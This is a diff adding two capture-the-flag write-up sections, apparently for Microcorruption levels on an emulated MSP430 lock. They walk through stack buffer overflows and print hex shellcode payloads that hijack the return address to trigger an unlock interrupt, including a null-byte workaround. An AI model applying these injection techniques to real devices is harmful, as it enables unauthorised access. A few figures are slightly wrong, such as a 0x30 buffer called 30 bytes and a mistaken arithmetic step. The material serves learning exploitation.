@@ -255,3 +255,235 @@ We now access the other hidden branch... and it just unlocks it
 
 Again, it seems like not being bogged down in the details (e.g. the `enc` function)
 pays off.
+
+`Whitehorse`_
+-------------
+
+This level closely resembles Johannesburg, but with the notable difference of
+containing no `unlock_door` function. Again, `main` calls a single `login` function
+where we see a new `conditional_unlock_door` function
+
+.. code:: assembly
+
+  44f4 <login>
+  44f4:  3150 f0ff      add	#0xfff0, sp
+  44f8:  3f40 7044      mov	#0x4470 "Enter the password to continue.", r15
+  44fc:  b012 9645      call	#0x4596 <puts>
+  4500:  3f40 9044      mov	#0x4490 "Remember: passwords are between 8 and 16 characters.", r15
+  4504:  b012 9645      call	#0x4596 <puts>
+  4508:  3e40 3000      mov	#0x30, r14
+  450c:  0f41           mov	sp, r15
+  450e:  b012 8645      call	#0x4586 <getsn>
+  4512:  0f41           mov	sp, r15
+  4514:  b012 4644      call	#0x4446 <conditional_unlock_door>
+  4518:  0f93           tst	r15
+  451a:  0324           jz	#0x4522 <login+0x2e>
+  451c:  3f40 c544      mov	#0x44c5 "Access granted.", r15
+  4520:  023c           jmp	#0x4526 <login+0x32>
+  4522:  3f40 d544      mov	#0x44d5 "That password is not correct.", r15
+  4526:  b012 9645      call	#0x4596 <puts>
+  452a:  3150 1000      add	#0x10, sp
+  452e:  3041           ret
+
+Right away we notice that we have a 30 bytes input buffer from `0x4508` and that
+the same exploit from the jump in the stack pointer right before the end of
+`login` might be usable. Sending a `pattern` payload confirms it (from `0x452a`):
+
+.. code:: assembly
+
+  > r sp+10
+     40b2:   655a 5a5a 665a 5a5a  eZZZfZZZ
+     40ba:   675a 5a5a 685a 5a5a  gZZZhZZZ
+     40c2:   695a 5a5a 6a5a 5a5a  iZZZjZZZ
+     40ca:   6b5a 5a5a 6c5a 5a5a  kZZZlZZZ
+
+So it's clear we can manipulate the instruction pointer when `login` returns,
+but now the question becomes to where? Previously we could jump to an existing
+memory location which would unlock the door, but now this is unavailable.
+
+However, we still have access to the `INT` function, which unlocks the door if
+provided the argument `0x7f` as we could see in previous challenges.
+
+It seems like we now have to make the instruction pointer point to some CPU
+instructions we crafted ourselves rather than a simple memory location!
+
+Looking at instructions from `conditional_unlock_door`, we can gather the pieces
+we need:
+
+.. code:: assembly
+
+  445c:  3012 7e00      push	#0x7e
+  4460:  b012 3245      call	#0x4532 <INT>
+
+we can see that the `opcode` for `call` is `b012` and that the opcode for `push`. 
+is `3012`.
+
+To summarize, the plan is to
+
+1. Store a memory location at index 16 of the input buffer (`eZZZ`)
+2. That memory location should point to somewhere in the input buffer itself where
+   we stored CPU instructions to load `0x7f` on the stack and then call `INT`
+
+So given the memory location must be at `0x40b2`, we can point right after those
+2 bytes to `0x40b4` (minding the endianness) and insert `3012 7f00 b012 3245`,
+which would be "call `INT` with `0x7f`.
+
+.. code:: python
+
+ >>> print((b"A"*16 + bytearray.fromhex("b440 3012 7f00 b012 3245")).hex())
+ >>> '41414141414141414141414141414141b44030127f00b0123245'
+
+ Re-running with this payload and stepping when the function returns, we can
+ see that it seems to work!
+
+.. code:: assembly
+
+  > r pc
+     40b4:   3012 7f00 b012 3245  0....2E
+     40bc:   0000 0000 0000 0000  ........
+     40c4:   0000 0000 0000 0000  ........
+     40cc:   0000 0000 0000 0000  ........
+
+and we can see the CPU processing the instruction we injected
+
+.. code:: assembly
+
+  3012 7f00
+  push #0x7f
+
+Stepping once more, we can see the instruction worked
+
+.. code:: assembly
+
+  > r sp
+     40b2:   7f00 3012 7f00 b012  .0....
+     40ba:   3245 0000 0000 0000  2E......
+     40c2:   0000 0000 0000 0000  ........
+     40ca:   0000 0000 0000 0000  ........
+
+and we can see the stack grew over the `0x40b4` location we injected in our buffer.
+
+Now, moment of truth:
+
+::
+
+  Our operatives are entering the building.
+  Go back to the world map to see what new warehouses they find.
+  The CPU completed in 5178 cycles.
+
+Let's GO! 
+
+`Montevideo`_
+-------------
+That stuff is fun.
+
+Again, the challenge has a similar look. Right off the bat, I noticed the addition
+of the `strcpy` call into the `login` function:
+
+.. code:: assembly
+
+  451a:  b012 dc45      call	#0x45dc <strcpy>
+
+This already got me thinking, maybe we can exploit the null delimiter in this 
+challenge. The rest of the `login` function seemed mostly the same as `Whitehorse`,
+so I decided to just try the solution from that problem (after tweaking the addresses).
+
+
+And there we have it, our buffer gets truncated after the null bytes (`0x00`).
+
+We can make a quick validation by sending a dummy `0x41411000104141`. I tried
+passing non-ASCII bytes (`0x10` s) just in case more involved filtering was going on.
+
+Rigth after the prompt, we can read `0x2400` and see our input perfectly:
+
+.. code:: assembly
+
+  > r 2400
+     2400:   4141 1000 1041 4100  AA...AA.
+     2408:   0000 0000 0000 0000  ........
+     2410:   0000 0000 0000 0000  ........
+     2418:   0000 0000 0000 0000  ........
+
+Stopping right before the `sp+10` instruction at the end of `login`, we can
+see that not only is our input truncated by the copy, our initial buffer is
+also flushed (presumably by the newly added `memset`).
+
+.. code:: assembly
+       
+  > r 2400
+     2400:   0000 0000 0000 0000  ........
+     2408:   0000 0000 0000 0000  ........
+     2410:   0000 0000 0000 0000  ........
+     2418:   0000 0000 0000 0000  ........
+
+  > r sp
+     43ee:   4141 1000 0000 0000  AA......
+     43f6:   0000 0000 0000 0000  ........
+     43fe:   3c44 3140 0044 1542  <D1@.D.B
+     4406:   5c01 75f3 35d0 085a  \.u.5..Z
+
+After spending a couple minutes thinking of ways to pass our unlocking payload
+(which will invariably contain a null byte since we must pass `0x007f` to the
+`INT` function), I couldn't figure out a way. Maybe it's possible by somehow
+having it at the end, but I couldn't see how we could chain the instructions we
+need for the door to unlock.
+
+So I had another idea, what if instead we reuse the same instruction injection
+technique, but to call `getsn`, the function that prompts us to pass the initial buffer.
+
+That way, we could pass null bytes while also preventing `memset` from being called.
+
+Being extra careful not passing any null bytes to our initial buffer (requires
+padding, changing the buffer size and address of the subsequent `getsn` call),
+we get something that looks like this:
+
+.. code:: python
+
+  >>> print((b"A"*16 + bytearray.fromhex("0244 4141 3e40 1010 3f40 2024 b012 a045 b012 2024")).hex())
+  >>> '41414141414141414141414141414141024441413e4010103f402024b012a045b0122024'
+
+where `0x4402` is the injected `pc` address, the 3 following instructions where
+ripped off from `login` to call `getsn` (see below) and finally we set a call
+to the next buffer we'll pass.
+
+.. code:: assembly
+
+  4508:  3e40 3000      mov	#0x30, r14
+  450c:  3f40 0024      mov	#0x2400, r15
+  4510:  b012 a045      call	#0x45a0 <getsn>
+
+Reusing our unlock payload but with a tweaked address:
+
+.. code:: python
+
+  >>> print(bytearray.fromhex("3012 7f00 b012 4c45").hex())
+  >>> '30127f00b0124c45'
+
+It works!
+
+::
+
+  Our operatives are entering the building.
+  Go back to the world map to see what new warehouses they find.
+  The CPU completed in 6924 cycles.
+
+
+I honestly doubt this was the intended way to solve the challenge, but it seems
+to work just fine.
+
+**NOTE:** I was right; a much simpler solution is to just use some arithmetic
+operations to compute `0x7f` and store it on a register such that no null bytes
+are involved.
+
+For instance, `0x0101` is the smallest number we can represent in hex without
+null bytes (also part of my previous solution). We can add `0xf7` to it which
+gives `0x0180`. Now we can't use the `add` instruction since we'd need to pass
+`0xf7`, but we can use `sub`:
+
+.. code:: assembly
+     
+  mov #0x0180, r15
+  sub #0x0101, r15
+  push r15
+
+This is a much more elegant solution!
